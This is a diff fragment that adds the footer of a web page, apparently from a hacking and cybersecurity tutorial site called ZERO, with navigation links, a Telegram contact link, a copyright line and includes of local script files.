+                        <li><a href="../../tools/index.html">Hacking Tools</a></li>
+                        <li><a href="../../security/index.html">Cybersecurity</a></li>
+                        <li><a href="../../ai/index.html">AI & ML</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Resources</h3>
+                    <ul>
+                        <li><a href="../../tutorials/index.html">Tutorials</a></li>
+                        <li><a href="../../articles/index.html">Articles</a></li>
+                        <li><a href="../../downloads/index.html">Downloads</a></li>
+                        <li><a href="../../forum/index.html">Community Forum</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Contact</h3>
+                    <ul>
+                        <li><a href="https://t.me/ZERO_Contact" target="_blank"><i class="fab fa-telegram"></i> Telegram</a></li>
+                        <li><a href="../../contact.html"><i class="fas fa-envelope"></i> Contact Form</a></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+        <div class="footer-bottom">
+            <p>&copy; 2025 ZERO. All Rights Reserved. The content on this website is for educational purposes only.</p>
+        </div>
+    </footer>
+
+    <script src="../../../js/script.js"></script>
+    <script src="../../../js/emoji.js"></script>
+    <script src="../../../js/comments.js"></script>
+    <script src="../../../js/terminal.js"></script>
+</body>
+</html> 
